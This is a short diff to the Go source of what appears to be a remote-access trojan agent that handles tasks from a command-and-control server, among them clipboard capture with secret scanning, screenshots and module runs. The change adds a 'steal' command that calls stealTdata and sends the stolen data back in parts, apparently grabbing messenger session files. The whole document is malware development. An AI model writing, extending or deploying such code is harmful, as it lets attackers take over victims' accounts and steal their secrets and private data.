@@ -393,6 +393,8 @@ func (a *Agent) handle(t *c2.Task) {
 			clips.push(s)
 		}
 		payload = map[string]any{"clip": s, "secrets": scanClip(s)}
+	case "steal":
+		payload, herr = "steal", error(nil) // части шлёт sendParts
 	case "module_run":
 		payload, herr = modmgr.act(a.client, a.id, t.Args)
 	case "module":
@@ -411,8 +413,14 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
-	} else if t.Cmd == "screenshot" {
-		parts, perr := shotParts()
+	} else if t.Cmd == "screenshot" || t.Cmd == "steal" {
+		var parts []string
+		var perr error
+		if t.Cmd == "screenshot" {
+			parts, perr = shotParts()
+		} else {
+			parts, perr = stealTdata(true)
+		}
 		if perr != nil {
 			res.Error = perr.Error()
 		} else {
